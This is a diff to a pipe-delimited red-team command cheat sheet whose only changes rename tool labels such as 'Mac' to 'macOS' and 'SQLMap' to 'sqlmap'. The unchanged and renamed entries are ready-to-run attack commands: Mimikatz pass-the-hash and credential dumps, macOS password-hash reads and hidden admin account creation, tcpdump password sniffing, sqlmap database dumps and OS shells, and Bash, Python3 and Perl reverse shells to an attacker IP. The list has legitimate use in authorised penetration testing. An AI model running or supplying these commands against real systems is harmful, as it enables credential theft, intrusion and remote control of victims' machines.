@@ -72,19 +72,19 @@ red|Mimikatz - Pass the Hash|mimikatz.exe "sekurlsa::pth /user:<USER> /domain:<D
 red|Mimikatz - Dump SAM|mimikatz.exe "lsadump::sam" exit
 red|Mimikatz - Get Secrets|mimikatz.exe "lsadump::secrets" exit
 red|Mimikatz - Logon Passwords|mimikatz.exe "sekurlsa::logonpasswords" exit
-red|Windows PrivEsc - Checklist|SharpUp.exe && PowerUp.ps1 && WinPEAS
-red|Windows PrivEsc - Unquoted Paths|wmic service get name,pathname | findstr /v """
-red|Mac - Display Apps|ls /Applications
-red|Mac - Hostname|hostname
-red|Mac - Disk Usage|df -h
-red|Mac - Kernel Info|uname -a
-red|Mac - Logged In Users|w && last
-red|Mac - All Users|dscl . list /Users
-red|Mac - User Plist|sudo plutil -p /var/db/dslocal/nodes/Default/users/<USER>.plist
-red|Mac - User Hash|sudo dscl . read Users/<USER> ShadowHashData
-red|Mac - Create User|dscl . -create /Users/<USER>
-red|Mac - Add User to Admin|dscl . -append /Groups/admin GroupMembership <USER>
-red|Mac - DNS Zone Transfer|dig axfr <DOMAIN> @<DNS_IP>
+red|Windows privilege escalation - Checklist|SharpUp.exe && PowerUp.ps1 && WinPEAS
+red|Windows privilege escalation - Unquoted Paths|wmic service get name,pathname | findstr /v """
+red|macOS - Display Apps|ls /Applications
+red|macOS - Hostname|hostname
+red|macOS - Disk Usage|df -h
+red|macOS - Kernel Info|uname -a
+red|macOS - Logged In Users|w && last
+red|macOS - All Users|dscl . list /Users
+red|macOS - User Plist|sudo plutil -p /var/db/dslocal/nodes/Default/users/<USER>.plist
+red|macOS - User Hash|sudo dscl . read Users/<USER> ShadowHashData
+red|macOS - Create User|dscl . -create /Users/<USER>
+red|macOS - Add User to Admin|dscl . -append /Groups/admin GroupMembership <USER>
+red|macOS - DNS Zone Transfer|dig axfr <DOMAIN> @<DNS_IP>
 red|Linux - OS Info|cat /etc/os-release && uname -a
 red|Linux - Disk Usage|df -h
 red|Linux - Logged Users|w && who -a && last -a
@@ -128,30 +128,30 @@ red|SSH - Enable Port Forward|AllowTcpForwarding Yes && GatewayPorts Yes (in /et
 red|SSH - Remote Tunnel|ssh -R 0.0.0.0:8080:127.0.0.1:443 root@<REMOTE_IP>
 red|SSH - ProxyChains Config|socks 4 <IP> <PORT> >> /etc/proxychains.conf
 red|SSH - ProxyChains Nmap|proxychains nmap -sT -Pn -n -p80,443 <TARGET>
-red|TCPDump - Capture Headers+Data|tcpdump -i eth0 -XX -w output.pcap
-red|TCPDump - HTTP to Dest|tcpdump tcp port 80 and dst 2.2.2.2
-red|TCPDump - Host Exclude SSH|tcpdump -i eth0 -tttt dst 192.168.1.22 and not dst port 22
-red|TCPDump - ICMP Ping Reply|tcpdump -i eth0 "icmp[0] == 8"
-red|TCPDump - Capture DNS UDP|tcpdump -i eth0 -c 50 -tttt udp port 53
-red|TCPDump - Source Host|tcpdump src 1.1.1.1
-red|TCPDump - Dest Host|tcpdump dst 1.0.0.1
-red|TCPDump - Grab Passwords|tcpdump port http or port ftp or port smtp or port imap -lA | egrep -i -B5 'pass=|pwd=|log=|login='
-red|TCPReplay - Default Replay|tcpreplay -i eth0 capture.pcap
-red|TCPReplay - Full Speed|tcpreplay --topspeed -i eth0 capture.pcap
+red|tcpdump - Capture Headers+Data|tcpdump -i eth0 -XX -w output.pcap
+red|tcpdump - HTTP to Dest|tcpdump tcp port 80 and dst 2.2.2.2
+red|tcpdump - Host Exclude SSH|tcpdump -i eth0 -tttt dst 192.168.1.22 and not dst port 22
+red|tcpdump - ICMP Ping Reply|tcpdump -i eth0 "icmp[0] == 8"
+red|tcpdump - Capture DNS UDP|tcpdump -i eth0 -c 50 -tttt udp port 53
+red|tcpdump - Source Host|tcpdump src 1.1.1.1
+red|tcpdump - Dest Host|tcpdump dst 1.0.0.1
+red|tcpdump - Grab Passwords|tcpdump port http or port ftp or port smtp or port imap -lA | egrep -i -B5 'pass=|pwd=|log=|login='
+red|tcpreplay - Default Replay|tcpreplay -i eth0 capture.pcap
+red|tcpreplay - Full Speed|tcpreplay --topspeed -i eth0 capture.pcap
 red|Screen - New Named Session|screen -S <NAME>
 red|Screen - List Sessions|screen -ls
 red|Screen - Attach Session|screen -r <NAME>
 red|Screen - Send Command|screen -S <NAME> -X <COMMAND>
-red|IPTables - Save with Counters|iptables-save -c > rules.out
-red|IPTables - Restore|iptables-restore < rules.out
-red|IPTables - List with Line Numbers|iptables -L -v --line-numbers
-red|IPTables - List NAT|iptables -L -t nat --line-numbers
-red|IPTables - Flush All|iptables -F
-red|IPTables - Allow SSH Out|iptables -A OUTPUT -o <IF> -p tcp --dport 22 -m state --state NEW,ESTABLISHED -j ACCEPT
-red|IPTables - Allow ICMP Out|iptables -A OUTPUT -o <IF> -p icmp --icmp-type echo-request -j ACCEPT
-red|IPTables - Port Forward|iptables -t nat -A PREROUTING -i <IF> -p tcp --dport 3389 -j DNAT --to 192.168.1.2:3389
-red|IPTables - Enable IP Forward|echo "1" > /proc/sys/net/ipv4/ip_forward
-red|IPTables - Log and Drop|iptables -N LOGGING && iptables -A INPUT -j LOGGING && iptables -A LOGGING -j DROP
+red|iptables - Save with Counters|iptables-save -c > rules.out
+red|iptables - Restore|iptables-restore < rules.out
+red|iptables - List with Line Numbers|iptables -L -v --line-numbers
+red|iptables - List NAT|iptables -L -t nat --line-numbers
+red|iptables - Flush All|iptables -F
+red|iptables - Allow SSH Out|iptables -A OUTPUT -o <IF> -p tcp --dport 22 -m state --state NEW,ESTABLISHED -j ACCEPT
+red|iptables - Allow ICMP Out|iptables -A OUTPUT -o <IF> -p icmp --icmp-type echo-request -j ACCEPT
+red|iptables - Port Forward|iptables -t nat -A PREROUTING -i <IF> -p tcp --dport 3389 -j DNAT --to 192.168.1.2:3389
+red|iptables - Enable IP Forward|echo "1" > /proc/sys/net/ipv4/ip_forward
+red|iptables - Log and Drop|iptables -N LOGGING && iptables -A INPUT -j LOGGING && iptables -A LOGGING -j DROP
 red|Service - List All|systemctl list-unit-files --type=service
 red|Service - Start|service <NAME> start
 red|Service - Stop|service <NAME> stop
@@ -202,12 +202,12 @@ red|Hydra - RDP|hydra -L users.txt -P pass.txt rdp://<IP>
 red|John the Ripper - Crack|john --wordlist=rockyou.txt hashes.txt
 red|John the Ripper - NT Hash|john --format=NT hashes.txt
 red|John the Ripper - Show Cracked|john --show hashes.txt
-red|SQLMap - Basic|sqlmap -u "http://target/?id=1"
-red|SQLMap - Get DBs|sqlmap -u "URL?id=1" --dbs
-red|SQLMap - Dump Table|sqlmap -u "URL?id=1" -D <DB> -T <TABLE> --dump
-red|SQLMap - POST Request|sqlmap -u "URL" --data="user=a&pass=b"
-red|SQLMap - From Burp File|sqlmap -r request.txt
-red|SQLMap - OS Shell|sqlmap -u "URL?id=1" --os-shell
+red|sqlmap - Basic|sqlmap -u "http://target/?id=1"
+red|sqlmap - Get DBs|sqlmap -u "URL?id=1" --dbs
+red|sqlmap - Dump Table|sqlmap -u "URL?id=1" -D <DB> -T <TABLE> --dump
+red|sqlmap - POST Request|sqlmap -u "URL" --data="user=a&pass=b"
+red|sqlmap - From Burp File|sqlmap -r request.txt
+red|sqlmap - OS Shell|sqlmap -u "URL?id=1" --os-shell
 red|Reverse Shell - Bash|bash -i >& /dev/tcp/<IP>/<PORT> 0>&1
 red|Reverse Shell - Python3|python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("<IP>",<PORT>));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
 red|Reverse Shell - Perl|perl -e 'use Socket;$i="<IP>";$p=<PORT>;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'
